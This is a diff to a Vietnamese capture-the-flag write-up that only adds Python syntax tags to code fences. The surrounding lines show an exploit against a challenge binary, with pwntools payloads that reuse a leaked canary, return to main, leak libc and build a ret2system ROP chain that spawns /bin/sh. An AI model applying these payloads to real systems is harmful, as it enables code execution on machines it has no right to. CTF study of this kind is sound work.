@@ -42,7 +42,7 @@ main = saved_rbp + 0x28
 - Và khi so sánh địa chỉ đầu hàm main() ở địa chỉ hàm main() ở saved-rip thì em thấy chỉ khác có 1 byte đầu. Nên em chỉ cần ghi đè saved-rip 1 byte là `a2` thì sẽ nhảy luôn về được đầu hàm main.
 
 ### RETURN TO MAIN
-```
+```py
 payload = b'A'*24
 payload += p64(canary)
 payload += p64(0)
@@ -52,7 +52,7 @@ p.sendafter(b'> ',payload)
 - Sau khi nhảy về main thì em sẽ leak tiếp libc
 
 ### LIBC LEAK
-```
+```py
 payload = b'P'*0x40
 p.sendafter(b'> ',payload)
 p.recvuntil(b'P'*0x40)
@@ -65,7 +65,7 @@ libc.address = libc_leak-0x2a641
 - Leak được libc thì em sẽ tính offset để có được libc base rồi tìm gadget
 
 ### RETURN TO SYSTEM
-```
+```py
 pop_rdi = 0x000000000003d61d + libc.address
 payload = b'A'*24 + p64(canary) + p64(0) + p64(pop_rdi) + p64(next(libc.search(b'/bin/sh'))) + p64(libc.sym['system'])
 p.sendafter(b'> ', payload)
@@ -76,7 +76,7 @@ p.sendafter(b'> ', payload)
 
 
 ## Script của em
-```
+```py
 #!/usr/bin/env python3
 
 from pwn import *
